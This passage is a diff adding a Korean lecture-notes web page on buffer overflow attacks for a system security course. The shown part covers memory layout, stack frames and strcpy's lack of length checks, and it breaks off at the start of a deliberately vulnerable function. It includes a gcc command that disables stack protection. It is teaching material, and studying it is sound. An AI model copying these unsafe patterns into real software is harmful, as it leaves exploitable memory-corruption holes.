@@ -1,0 +1,1347 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex">
+<title>System Security Ch 7: Buffer Overflow Attacks — 강의 정리</title>
+<style>
+
+  :root {
+    --bg: #0a0e1a;
+    --surface: #111827;
+    --surface-2: #1a2235;
+    --surface-3: #232d44;
+    --border: #2d3850;
+    --text: #e5e9f0;
+    --text-dim: #9aa5b8;
+    --text-mute: #6b7488;
+    --accent: #4f8cff;
+    --accent-2: #38bdf8;
+    --green: #34d399;
+    --amber: #fbbf24;
+    --red: #f87171;
+    --purple: #a78bfa;
+    --pink: #f472b6;
+    --code-bg: #0d1322;
+    --code-border: #1e293b;
+    --stack-fill: #1e2a44;
+    --stack-active: #2a3b5e;
+    --reg-fill: #26324d;
+    --shadow: 0 8px 30px rgba(0,0,0,0.45);
+    --mono: 'Menlo', 'Courier New', monospace;
+    --sans: 'Apple SD Gothic Neo', 'Malgun Gothic', sans-serif;
+    --head: 'Impact', 'Arial Narrow', sans-serif;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  html { scroll-behavior: smooth; scroll-padding-top: 20px; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--sans);
+    line-height: 1.7;
+    font-size: 16px;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  /* ===== Layout ===== */
+  .layout { display: flex; max-width: 1400px; margin: 0 auto; }
+
+  /* ===== TOC Sidebar ===== */
+  .toc {
+    position: sticky;
+    top: 0;
+    align-self: flex-start;
+    width: 280px;
+    height: 100vh;
+    overflow-y: auto;
+    padding: 28px 18px 60px;
+    border-right: 1px solid var(--border);
+    background: linear-gradient(180deg, #0c1120, #0a0e1a);
+    flex-shrink: 0;
+  }
+  .toc-brand {
+    font-family: var(--head);
+    font-size: 22px;
+    letter-spacing: 1px;
+    color: var(--accent-2);
+    margin-bottom: 4px;
+  }
+  .toc-sub { font-size: 12px; color: var(--text-mute); margin-bottom: 22px; letter-spacing: 0.5px; }
+  .toc a {
+    display: flex;
+    gap: 10px;
+    align-items: baseline;
+    text-decoration: none;
+    color: var(--text-dim);
+    font-size: 13.5px;
+    padding: 7px 10px;
+    border-radius: 7px;
+    border-left: 2px solid transparent;
+    transition: all 0.15s ease;
+    margin-bottom: 2px;
+  }
+  .toc a:hover { background: var(--surface-2); color: var(--text); }
+  .toc a.active {
+    background: var(--surface-3);
+    color: #fff;
+    border-left: 2px solid var(--accent);
+    font-weight: 600;
+  }
+  .toc a .num {
+    font-family: var(--mono);
+    font-size: 11px;
+    color: var(--accent-2);
+    min-width: 20px;
+  }
+  .toc a.active .num { color: var(--accent); }
+
+  /* ===== Main ===== */
+  main { flex: 1; min-width: 0; padding: 40px 48px 120px; }
+
+  .doc-header {
+    margin-bottom: 48px;
+    padding-bottom: 28px;
+    border-bottom: 2px solid var(--border);
+  }
+  .doc-header .eyebrow {
+    font-size: 13px; color: var(--accent-2); letter-spacing: 2px;
+    text-transform: uppercase; margin-bottom: 10px;
+  }
+  .doc-header h1 {
+    font-family: var(--head);
+    font-size: 46px;
+    letter-spacing: 1px;
+    line-height: 1.1;
+    color: #fff;
+    margin-bottom: 14px;
+  }
+  .doc-header .meta {
+    font-size: 14px; color: var(--text-mute);
+    display: flex; gap: 18px; flex-wrap: wrap;
+  }
+  .doc-header .meta span { display: inline-flex; align-items: center; gap: 6px; }
+
+  /* ===== Section ===== */
+  section { margin-bottom: 64px; scroll-margin-top: 20px; }
+  .sec-head { display: flex; align-items: center; gap: 16px; margin-bottom: 24px; }
+  .sec-num {
+    font-family: var(--head);
+    font-size: 30px;
+    color: var(--accent);
+    background: var(--surface-2);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 4px 16px;
+    letter-spacing: 1px;
+  }
+  .sec-head h2 {
+    font-family: var(--head);
+    font-size: 30px;
+    letter-spacing: 0.5px;
+    color: #fff;
+  }
+  .sec-divider { height: 2px; background: linear-gradient(90deg, var(--accent), transparent); margin-top: -14px; margin-bottom: 26px; border-radius: 2px; }
+
+  /* ===== Card ===== */
+  .card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 14px;
+    padding: 24px 26px;
+    margin-bottom: 20px;
+    box-shadow: var(--shadow);
+  }
+  .card h3 {
+    font-size: 19px; color: #fff; margin-bottom: 14px;
+    display: flex; align-items: center; gap: 10px;
+  }
+  .card h3 .tag {
+    font-family: var(--mono); font-size: 12px; font-weight: 400;
+    background: var(--surface-3); color: var(--accent-2);
+    padding: 2px 9px; border-radius: 6px; border: 1px solid var(--border);
+  }
+  .card h4 { font-size: 15.5px; color: var(--accent-2); margin: 18px 0 8px; }
+  .card p { margin-bottom: 10px; color: var(--text); }
+  .card ul { margin: 6px 0 12px 4px; list-style: none; }
+  .card ul li {
+    position: relative; padding-left: 20px; margin-bottom: 7px; color: var(--text);
+  }
+  .card ul li::before {
+    content: "▸"; position: absolute; left: 0; color: var(--accent); font-size: 13px; top: 1px;
+  }
+  .card ul ul { margin: 6px 0 6px 6px; }
+  .card ul ul li::before { content: "·"; color: var(--text-mute); font-size: 18px; top: -3px; }
+
+  .lead { color: var(--text-dim); font-size: 15px; margin-bottom: 18px; }
+
+  /* ===== Code ===== */
+  code.inline {
+    font-family: var(--mono); font-size: 13.5px;
+    background: var(--code-bg); color: var(--accent-2);
+    padding: 1px 7px; border-radius: 5px; border: 1px solid var(--code-border);
+  }
+  pre {
+    background: var(--code-bg);
+    border: 1px solid var(--code-border);
+    border-radius: 10px;
+    padding: 16px 18px;
+    overflow-x: auto;
+    margin: 12px 0 14px;
+    font-family: var(--mono);
+    font-size: 13.5px;
+    line-height: 1.65;
+  }
+  pre code { font-family: var(--mono); color: var(--text); }
+  .c-kw   { color: #c792ea; }
+  .c-reg  { color: #82aaff; }
+  .c-num  { color: #f78c6c; }
+  .c-str  { color: #c3e88d; }
+  .c-com  { color: #5a6680; font-style: italic; }
+  .c-fn   { color: #ffcb6b; }
+  .c-op   { color: #89ddff; }
+  .c-hl   { background: rgba(248,113,113,0.18); border-radius: 3px; }
+
+  /* ===== Two-column card (설명 좌 / 그래프 우) ===== */
+  .split {
+    display: grid; grid-template-columns: 1fr 1fr; gap: 24px; align-items: center;
+  }
+  .split .desc p { font-size: 14.5px; }
+  .svg-wrap { background: var(--surface-2); border: 1px solid var(--border); border-radius: 12px; padding: 14px; }
+  .svg-wrap svg { width: 100%; display: block; }
+  .svg-caption { text-align: center; font-size: 12px; color: var(--text-mute); margin-top: 8px; font-family: var(--mono); }
+
+  /* ===== Table ===== */
+  .tbl-wrap { overflow-x: auto; margin: 10px 0 14px; border-radius: 10px; border: 1px solid var(--border); }
+  table { width: 100%; border-collapse: collapse; font-size: 13.5px; min-width: 520px; }
+  thead th {
+    background: var(--surface-3); color: #fff; text-align: left;
+    padding: 11px 14px; font-weight: 600; border-bottom: 2px solid var(--border);
+  }
+  tbody td { padding: 10px 14px; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  tbody tr:nth-child(even) { background: var(--surface); }
+  tbody tr:last-child td { border-bottom: none; }
+  td.mono, th.mono { font-family: var(--mono); font-size: 12.5px; }
+  .byte { color: var(--red); font-family: var(--mono); }
+  .asm { color: var(--accent-2); font-family: var(--mono); }
+
+  /* ===== Callout ===== */
+  .callout {
+    border-left: 3px solid var(--accent);
+    background: var(--surface-2);
+    border-radius: 0 10px 10px 0;
+    padding: 14px 18px; margin: 14px 0;
+    font-size: 14.5px;
+  }
+  .callout.warn { border-left-color: var(--amber); }
+  .callout.warn::before { content: "⚠ "; color: var(--amber); }
+  .callout.key { border-left-color: var(--green); }
+  .callout.key strong { color: var(--green); }
+  .callout.q { border-left-color: var(--purple); }
+  .callout.q::before { content: "Q. "; color: var(--purple); font-weight: 700; }
+
+  .slide-ref {
+    display: inline-block; font-family: var(--mono); font-size: 11px;
+    color: var(--text-mute); background: var(--code-bg);
+    padding: 1px 7px; border-radius: 4px; border: 1px solid var(--code-border);
+    margin-left: 8px;
+  }
+
+  /* ===== Summary ===== */
+  .summary-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(230px, 1fr)); gap: 16px; }
+  .summary-item {
+    background: var(--surface-2); border: 1px solid var(--border);
+    border-radius: 12px; padding: 18px 20px;
+  }
+  .summary-item .n { font-family: var(--head); font-size: 24px; color: var(--accent); }
+  .summary-item h4 { color: #fff; font-size: 15px; margin: 6px 0; }
+  .summary-item p { font-size: 13px; color: var(--text-dim); margin: 0; }
+
+  footer {
+    margin-top: 60px; padding-top: 24px; border-top: 1px solid var(--border);
+    font-size: 12.5px; color: var(--text-mute); text-align: center;
+  }
+
+  /* SVG shared text styles */
+  text { font-family: 'Apple SD Gothic Neo','Malgun Gothic',sans-serif; }
+  .svg-mono { font-family: 'Menlo','Courier New',monospace; }
+
+  @media (max-width: 1024px) {
+    .toc { display: none; }
+    main { padding: 28px 22px 100px; }
+    .split { grid-template-columns: 1fr; }
+    .doc-header h1 { font-size: 34px; }
+  }
+
+</style>
+</head>
+<body>
+<div class="layout">
+
+  <nav class="toc">
+    <div class="toc-brand">BUFFER OVERFLOW</div>
+    <div class="toc-sub">System Security · Ch 7</div>
+    <a href="#s01"><span class="num">01</span><span>가상 메모리 &amp; 메모리 구조</span></a>
+    <a href="#s02"><span class="num">02</span><span>함수 호출과 스택 프레임</span></a>
+    <a href="#s03"><span class="num">03</span><span>버퍼 오버플로우 원리</span></a>
+    <a href="#s04"><span class="num">04</span><span>실습 환경 &amp; 취약 프로그램</span></a>
+    <a href="#s05"><span class="num">05</span><span>Task A — 리턴 주소까지 거리</span></a>
+    <a href="#s06"><span class="num">06</span><span>Task B — 주소 추정 &amp; NOP</span></a>
+    <a href="#s07"><span class="num">07</span><span>badfile 구조 &amp; 실행</span></a>
+    <a href="#s08"><span class="num">08</span><span>Shellcode 구성 원리</span></a>
+    <a href="#s09"><span class="num">09</span><span>대응책 개요 &amp; 개발자</span></a>
+    <a href="#s10"><span class="num">10</span><span>OS (1) — ASLR</span></a>
+    <a href="#s11"><span class="num">11</span><span>OS (2) — Shell Defense</span></a>
+    <a href="#s12"><span class="num">12</span><span>OS (3) — NX bit</span></a>
+    <a href="#s13"><span class="num">13</span><span>Compiler — StackGuard</span></a>
+    <a href="#s14"><span class="num">14</span><span>Heap Overflow</span></a>
+    <a href="#s15"><span class="num">15</span><span>요약 &amp; Appendix</span></a>
+  </nav>
+
+  <main>
+    <div class="doc-header">
+      <div class="eyebrow">System Security · Seungsoo Lee · INU CCLAB</div>
+      <h1>Ch 7 : Buffer Overflow Attacks</h1>
+      <div class="meta">
+        <span>🖥 SEED VM / x86 32-bit</span>
+        <span>🔧 gcc · gdb · python</span>
+        <span>📑 강의 정리 (오프라인 독립 파일)</span>
+      </div>
+    </div>
+
+    <!-- 01 -->
+    <section id="s01">
+      <div class="sec-head"><span class="sec-num">01</span><h2>가상 메모리 &amp; 프로그램 메모리 구조</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Virtual Address vs. Physical Address <span class="tag">slide 2</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p>각 프로세스(Notepad.exe, MyApp.exe)는 <strong>자기만의 가상 주소 공간</strong>(0000000000 ~ 7FFFFFFFFF)을 가진다. 강의에서는 32비트 기준으로, 한 프로세스가 통째로 <strong>4GB 가상 공간</strong>을 할당받는다고 설명했다.</p>
+            <ul>
+              <li>두 프로세스가 <strong>같은 가상 주소</strong>(<code class="inline">7F793950000</code>)를 써도, 실제로는 <strong>서로 다른 물리 페이지</strong>에 매핑된다.</li>
+              <li>가상→물리 변환은 OS(페이지 테이블)가 담당.</li>
+              <li>이후 gdb로 보는 <code class="inline">0xbfffeaf8</code> 같은 값은 모두 <strong>가상 주소</strong>다.</li>
+            </ul>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 520 400" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arA" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#9aa5b8"/></marker></defs>
+              <text x="100" y="28" fill="#e5e9f0" font-size="12" text-anchor="middle">Virtual · Notepad</text>
+              <text x="260" y="28" fill="#e5e9f0" font-size="12" text-anchor="middle">Physical pages</text>
+              <text x="420" y="28" fill="#e5e9f0" font-size="12" text-anchor="middle">Virtual · MyApp</text>
+              <rect x="45" y="45" width="110" height="320" fill="#111827" stroke="#4a5a7a"/>
+              <text x="50" y="60" fill="#9aa5b8" font-size="9" class="svg-mono">0000000000</text>
+              <rect x="45" y="125" width="110" height="36" fill="#2a3b5e" stroke="#4a5a7a"/>
+              <rect x="45" y="161" width="110" height="36" fill="#2a3b5e" stroke="#4a5a7a"/>
+              <rect x="45" y="197" width="110" height="36" fill="#2a3b5e" stroke="#4a5a7a"/>
+              <text x="50" y="146" fill="#e5e9f0" font-size="9" class="svg-mono">7F793950000</text>
+              <text x="50" y="182" fill="#e5e9f0" font-size="9" class="svg-mono">7F793951000</text>
+              <text x="50" y="218" fill="#e5e9f0" font-size="9" class="svg-mono">7F793952000</text>
+              <text x="50" y="358" fill="#9aa5b8" font-size="9" class="svg-mono">7FFFFFFFFF</text>
+              <rect x="365" y="45" width="110" height="320" fill="#111827" stroke="#4a5a7a"/>
+              <text x="370" y="60" fill="#9aa5b8" font-size="9" class="svg-mono">0000000000</text>
+              <rect x="365" y="125" width="110" height="36" fill="#2a3b5e" stroke="#4a5a7a"/>
+              <rect x="365" y="161" width="110" height="36" fill="#2a3b5e" stroke="#4a5a7a"/>
+              <text x="370" y="146" fill="#e5e9f0" font-size="9" class="svg-mono">7F793950000</text>
+              <text x="370" y="182" fill="#e5e9f0" font-size="9" class="svg-mono">7F793951000</text>
+              <text x="370" y="358" fill="#9aa5b8" font-size="9" class="svg-mono">7FFFFFFFFF</text>
+              <rect x="215" y="55" width="90" height="30" fill="#1e2a44" stroke="#38bdf8"/><text x="260" y="74" fill="#e5e9f0" font-size="9" text-anchor="middle" class="svg-mono">33CE0000</text>
+              <rect x="215" y="120" width="90" height="30" fill="#1e2a44" stroke="#38bdf8"/><text x="260" y="139" fill="#e5e9f0" font-size="9" text-anchor="middle" class="svg-mono">63A20000</text>
+              <rect x="215" y="195" width="90" height="30" fill="#1e2a44" stroke="#a78bfa"/><text x="260" y="214" fill="#e5e9f0" font-size="9" text-anchor="middle" class="svg-mono">AFDA0000</text>
+              <rect x="215" y="255" width="90" height="30" fill="#1e2a44" stroke="#a78bfa"/><text x="260" y="274" fill="#e5e9f0" font-size="9" text-anchor="middle" class="svg-mono">B2BA5000</text>
+              <rect x="215" y="315" width="90" height="30" fill="#1e2a44" stroke="#a78bfa"/><text x="260" y="334" fill="#e5e9f0" font-size="9" text-anchor="middle" class="svg-mono">BC650000</text>
+              <path d="M155,143 C190,143 180,270 213,270" fill="none" stroke="#a78bfa" stroke-width="1.2" marker-end="url(#arA)"/>
+              <path d="M155,179 C185,179 180,330 213,330" fill="none" stroke="#a78bfa" stroke-width="1.2" marker-end="url(#arA)"/>
+              <path d="M155,215 L213,210" fill="none" stroke="#a78bfa" stroke-width="1.2" marker-end="url(#arA)"/>
+              <path d="M365,143 C330,143 340,70 307,70" fill="none" stroke="#38bdf8" stroke-width="1.2" marker-end="url(#arA)"/>
+              <path d="M365,179 L307,135" fill="none" stroke="#38bdf8" stroke-width="1.2" marker-end="url(#arA)"/>
+              <text x="260" y="385" fill="#6b7488" font-size="10" text-anchor="middle">같은 가상 주소 → 다른 물리 페이지</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Program Memory Stack — 변수는 어디에 저장되는가 <span class="tag">slide 3</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code><span class="c-kw">int</span> x = <span class="c-num">100</span>;
+<span class="c-kw">int</span> <span class="c-fn">main</span>() {
+  <span class="c-kw">int</span>   a=<span class="c-num">2</span>;          <span class="c-com">// stack</span>
+  <span class="c-kw">float</span> b=<span class="c-num">2.5</span>;        <span class="c-com">// stack</span>
+  <span class="c-kw">static int</span> y;       <span class="c-com">// BSS</span>
+  <span class="c-kw">int</span> *ptr = <span class="c-fn">malloc</span>(<span class="c-num">2</span>*<span class="c-kw">sizeof</span>(<span class="c-kw">int</span>)); <span class="c-com">// heap</span>
+  ptr[<span class="c-num">0</span>]=<span class="c-num">5</span>; ptr[<span class="c-num">1</span>]=<span class="c-num">6</span>;
+  <span class="c-fn">free</span>(ptr);
+  <span class="c-kw">return</span> <span class="c-num">1</span>;
+}</code></pre>
+            <ul>
+              <li><strong>Stack</strong>: 지역변수 <code class="inline">a</code>, <code class="inline">b</code>, 포인터 변수 <code class="inline">ptr</code> 자신</li>
+              <li><strong>Heap</strong>: <code class="inline">malloc</code>으로 할당돼 <code class="inline">ptr</code>이 가리키는 영역</li>
+              <li><strong>BSS</strong>: 초기화 안 된 static <code class="inline">y</code> · <strong>Data</strong>: 초기화된 전역 <code class="inline">x</code></li>
+              <li><strong>Text</strong>: 기계어 명령들(EIP가 가리킴)</li>
+            </ul>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 440 420" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arB" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#f87171"/></marker>
+              <marker id="arBg" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#9aa5b8"/></marker></defs>
+              <line x1="230" y1="40" x2="230" y2="390" stroke="#4a5a7a"/><line x1="390" y1="40" x2="390" y2="390" stroke="#4a5a7a"/>
+              <text x="222" y="60" fill="#9aa5b8" font-size="11" text-anchor="end">(High address)</text>
+              <rect x="230" y="55" width="160" height="45" fill="#2a3b5e" stroke="#4a5a7a"/><text x="310" y="83" fill="#fff" font-size="14" text-anchor="middle">Stack</text>
+              <line x1="310" y1="108" x2="310" y2="128" stroke="#9aa5b8" marker-end="url(#arBg)"/>
+              <line x1="310" y1="175" x2="310" y2="155" stroke="#9aa5b8" marker-end="url(#arBg)"/>
+              <rect x="230" y="180" width="160" height="45" fill="#2a3b5e" stroke="#4a5a7a"/><text x="310" y="208" fill="#fff" font-size="14" text-anchor="middle">Heap</text>
+              <rect x="230" y="225" width="160" height="40" fill="#1e2a44" stroke="#4a5a7a"/><text x="310" y="250" fill="#e5e9f0" font-size="13" text-anchor="middle">BSS segment</text>
+              <rect x="230" y="265" width="160" height="40" fill="#1e2a44" stroke="#4a5a7a"/><text x="310" y="290" fill="#e5e9f0" font-size="13" text-anchor="middle">Data segment</text>
+              <rect x="230" y="305" width="160" height="40" fill="#1e2a44" stroke="#4a5a7a"/><text x="310" y="330" fill="#e5e9f0" font-size="13" text-anchor="middle">Text segment</text>
+              <text x="222" y="365" fill="#9aa5b8" font-size="11" text-anchor="end">(Low address)</text>
+              <text x="35" y="82" fill="#e5e9f0" font-size="13" class="svg-mono">a, b, ptr</text>
+              <line x1="120" y1="78" x2="226" y2="78" stroke="#f87171" stroke-width="1.4" marker-end="url(#arB)"/>
+              <text x="35" y="196" fill="#e5e9f0" font-size="11">ptr → heap</text>
+              <line x1="120" y1="202" x2="226" y2="202" stroke="#f87171" stroke-width="1.4" marker-end="url(#arB)"/>
+              <text x="95" y="250" fill="#e5e9f0" font-size="13" class="svg-mono">y</text>
+              <line x1="115" y1="245" x2="226" y2="245" stroke="#f87171" stroke-width="1.4" marker-end="url(#arB)"/>
+              <text x="95" y="290" fill="#e5e9f0" font-size="13" class="svg-mono">x</text>
+              <line x1="115" y1="285" x2="226" y2="285" stroke="#f87171" stroke-width="1.4" marker-end="url(#arB)"/>
+            </svg>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 02 -->
+    <section id="s02">
+      <div class="sec-head"><span class="sec-num">02</span><h2>함수 호출과 스택 프레임</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>인자 순서와 ebp 기준 접근 <span class="tag">slide 4–5</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code><span class="c-kw">void</span> <span class="c-fn">func</span>(<span class="c-kw">int</span> a, <span class="c-kw">int</span> b) {
+   <span class="c-kw">int</span> x, y;
+   x = a + b;
+   y = a - b;
+}
+<span class="c-kw">void</span> <span class="c-fn">main</span>(<span class="c-kw">void</span>) { <span class="c-fn">func</span>(<span class="c-num">5</span>, <span class="c-num">10</span>); }</code></pre>
+            <p>어셈블리로 확인:</p>
+<pre><code>$ gcc <span class="c-hl">-S</span> prog.c
+$ gcc -m32 -fno-stack-protector -S prog.c
+$ more prog.s   <span class="c-com"># 또는 gdb</span></code></pre>
+          </div>
+          <div class="desc">
+            <h4>* frame pointer(ebp) 기준</h4>
+<pre><code><span class="c-fn">movl</span> <span class="c-num">12</span>(<span class="c-reg">%ebp</span>),<span class="c-reg">%eax</span>  <span class="c-com">; b = %ebp+12</span>
+<span class="c-fn">movl</span> <span class="c-num">8</span>(<span class="c-reg">%ebp</span>),<span class="c-reg">%edx</span>   <span class="c-com">; a = %ebp+8</span>
+<span class="c-fn">addl</span> <span class="c-reg">%edx</span>,<span class="c-reg">%eax</span>
+<span class="c-fn">movl</span> <span class="c-reg">%eax</span>,-<span class="c-num">8</span>(<span class="c-reg">%ebp</span>)  <span class="c-com">; x = %ebp-8</span></code></pre>
+            <ul>
+              <li>인자는 <strong>오른쪽부터</strong> push → <code class="inline">a=ebp+8</code>, <code class="inline">b=ebp+12</code></li>
+              <li><code class="inline">ebp+4</code>=Return Address, <code class="inline">ebp+0</code>=이전 프레임 포인터</li>
+              <li>지역변수는 ebp <strong>아래</strong>(음수) → <code class="inline">x=ebp-8</code></li>
+            </ul>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Function Call Stack <span class="tag">slide 6</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code><span class="c-kw">void</span> <span class="c-fn">f</span>(<span class="c-kw">int</span> a,<span class="c-kw">int</span> b){ <span class="c-kw">int</span> x; }
+<span class="c-kw">void</span> <span class="c-fn">main</span>(){
+  <span class="c-fn">f</span>(<span class="c-num">1</span>,<span class="c-num">2</span>);
+  <span class="c-fn">printf</span>(<span class="c-str">"hello world"</span>);
+}</code></pre>
+            <ul>
+              <li><strong>Frame pointer == EBP</strong></li>
+              <li><strong>Return Address(RA)</strong>: 함수 종료 후 돌아갈 위치 — 여기서는 <code class="inline">main()</code>의 <code class="inline">printf()</code></li>
+              <li><strong>Program Counter == EIP</strong>: <code class="inline">ret</code> 시 RA가 EIP로 복원됨</li>
+            </ul>
+            <div class="callout key"><strong>핵심:</strong> Return Address + 이전 프레임 포인터가 공격 지점. RA를 덮으면 종료 시 EIP가 공격자가 원하는 곳으로 간다.</div>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 440 380" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arC" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#9aa5b8"/></marker></defs>
+              <text x="18" y="38" fill="#e5e9f0" font-size="11">Stack</text><text x="18" y="52" fill="#e5e9f0" font-size="11">grows</text>
+              <line x1="33" y1="62" x2="33" y2="330" stroke="#9aa5b8" marker-end="url(#arC)"/>
+              <line x1="185" y1="30" x2="185" y2="350" stroke="#4a5a7a"/><line x1="325" y1="30" x2="325" y2="350" stroke="#4a5a7a"/>
+              <text x="333" y="48" fill="#9aa5b8" font-size="10">(High)</text>
+              <rect x="185" y="60" width="140" height="60" fill="#111827" stroke="#4a5a7a"/>
+              <text x="110" y="88" fill="#9aa5b8" font-size="11">main()</text><text x="110" y="103" fill="#9aa5b8" font-size="11">frame</text>
+              <rect x="185" y="125" width="140" height="32" fill="#1e2a44" stroke="#4a5a7a"/><text x="255" y="146" fill="#e5e9f0" font-size="12" text-anchor="middle">Value of b: 2</text>
+              <rect x="185" y="157" width="140" height="32" fill="#1e2a44" stroke="#4a5a7a"/><text x="255" y="178" fill="#e5e9f0" font-size="12" text-anchor="middle">Value of a: 1</text>
+              <rect x="185" y="189" width="140" height="32" fill="#2a3b5e" stroke="#f87171" stroke-width="2"/><text x="255" y="210" fill="#fff" font-size="12" text-anchor="middle">Return Address</text>
+              <rect x="185" y="221" width="140" height="32" fill="#2a3b5e" stroke="#f87171" stroke-width="2"/><text x="255" y="241" fill="#fff" font-size="11" text-anchor="middle">Prev Frame Ptr</text>
+              <rect x="185" y="253" width="140" height="32" fill="#1e2a44" stroke="#4a5a7a"/><text x="255" y="274" fill="#e5e9f0" font-size="12" text-anchor="middle">Value of x</text>
+              <text x="110" y="220" fill="#9aa5b8" font-size="11">f()</text><text x="110" y="235" fill="#9aa5b8" font-size="11">frame</text>
+              <text x="333" y="340" fill="#9aa5b8" font-size="10">(Low)</text>
+              <text x="333" y="205" fill="#38bdf8" font-size="10">→ printf()</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Stack Layout for Function Call Chain <span class="tag">slide 7</span></h3>
+        <p class="lead"><code class="inline">main() → foo() → bar()</code>처럼 호출이 중첩되면, 각 프레임에 이전 함수의 프레임 포인터가 체인처럼 저장된다. <strong>ebp</strong>는 항상 현재(가장 안쪽) 프레임을 가리킨다.</p>
+        <div class="svg-wrap">
+          <svg viewBox="0 0 640 260" xmlns="http://www.w3.org/2000/svg">
+            <defs><marker id="arD" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#9aa5b8"/></marker></defs>
+            <text x="18" y="35" fill="#e5e9f0" font-size="11">Stack grows</text>
+            <line x1="33" y1="45" x2="33" y2="215" stroke="#9aa5b8" marker-end="url(#arD)"/>
+            <line x1="150" y1="30" x2="150" y2="235" stroke="#4a5a7a"/><line x1="340" y1="30" x2="340" y2="235" stroke="#4a5a7a"/>
+            <text x="150" y="25" fill="#9aa5b8" font-size="10">(High address)</text>
+            <rect x="150" y="45" width="190" height="55" fill="#111827" stroke="#4a5a7a"/><text x="90" y="76" fill="#9aa5b8" font-size="12">main()</text>
+            <rect x="150" y="100" width="190" height="55" fill="#1e2a44" stroke="#4a5a7a"/><text x="245" y="132" fill="#e5e9f0" font-size="12" text-anchor="middle">main()'s Frame Ptr</text><text x="90" y="131" fill="#9aa5b8" font-size="12">foo()</text>
+            <rect x="150" y="155" width="190" height="55" fill="#2a3b5e" stroke="#4a5a7a"/><text x="245" y="187" fill="#e5e9f0" font-size="12" text-anchor="middle">foo()'s Frame Ptr</text><text x="90" y="186" fill="#9aa5b8" font-size="12">bar()</text>
+            <text x="150" y="228" fill="#9aa5b8" font-size="10">(Low address)</text>
+            <line x1="420" y1="182" x2="345" y2="182" stroke="#f87171" stroke-width="1.5" marker-end="url(#arD)"/>
+            <text x="425" y="178" fill="#f87171" font-size="12">Current Frame Ptr</text>
+            <text x="425" y="194" fill="#f87171" font-size="12" font-weight="bold">(ebp)</text>
+            <text x="540" y="70" fill="#e5e9f0" font-size="13">main()</text>
+            <line x1="555" y1="78" x2="555" y2="105" stroke="#9aa5b8" marker-end="url(#arD)"/>
+            <text x="543" y="125" fill="#e5e9f0" font-size="13">foo()</text>
+            <line x1="555" y1="133" x2="555" y2="160" stroke="#9aa5b8" marker-end="url(#arD)"/>
+            <text x="543" y="180" fill="#e5e9f0" font-size="13">bar()</text>
+          </svg>
+        </div>
+        <div class="callout key"><strong>프롤로그/에필로그:</strong> 함수 시작 시 <code class="inline">push %ebp; mov %esp,%ebp</code>(프롤로그), 종료 시 <code class="inline">leave</code>(=<code class="inline">mov %ebp,%esp; pop %ebp</code>) + <code class="inline">ret</code>(=<code class="inline">pop %eip</code>)로 프레임을 세우고 정리한다.</div>
+      </div>
+    </section>
+
+    <!-- 03 -->
+    <section id="s03">
+      <div class="sec-head"><span class="sec-num">03</span><h2>버퍼 오버플로우 원리</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Copy Data to Buffer — strcpy와 NULL 종료 <span class="tag">slide 8</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code><span class="c-kw">void</span> <span class="c-fn">main</span>() {
+  <span class="c-kw">char</span> src[<span class="c-num">40</span>]=<span class="c-str">"Hello world \0 Extra string"</span>;
+  <span class="c-kw">char</span> dest[<span class="c-num">40</span>];
+  <span class="c-fn">strcpy</span>(dest, src);  <span class="c-com">// src → dest</span>
+}</code></pre>
+            <p><code class="inline">strcpy</code>는 <strong>NULL 바이트(<code class="inline">\0</code>)를 만나면 복사를 멈춘다.</strong></p>
+            <ul>
+              <li>위 예에서 <code class="inline">dest</code>에는 <code class="inline">"Hello world "</code>까지만 복사된다.</li>
+              <li>이 성질이 나중에 <strong>공격 페이로드에 0x00이 있으면 안 되는</strong> 이유가 된다.</li>
+            </ul>
+          </div>
+          <div class="desc">
+            <div class="callout warn"><code class="inline">strcpy</code>는 <strong>길이를 확인하지 않는다.</strong> 복사 대상이 목적지 버퍼보다 크면 그대로 넘쳐 쓴다 — 이것이 오버플로우의 출발점.</div>
+            <div class="callout key"><strong>기억:</strong> 복사 종료 조건은 <strong>버퍼 크기</strong>가 아니라 <strong>NULL 바이트</strong>다.</div>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Buffer Overflow — 넘침이 일어나는 코드 <span class="tag">slide 9</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code><span class="c-kw">void</span> <span class="c-fn">foo</span>(<span class="c-kw">char</span> *str) {
+   <span class="c-kw">char</span> buffer[<span class="c-num">12</span>];
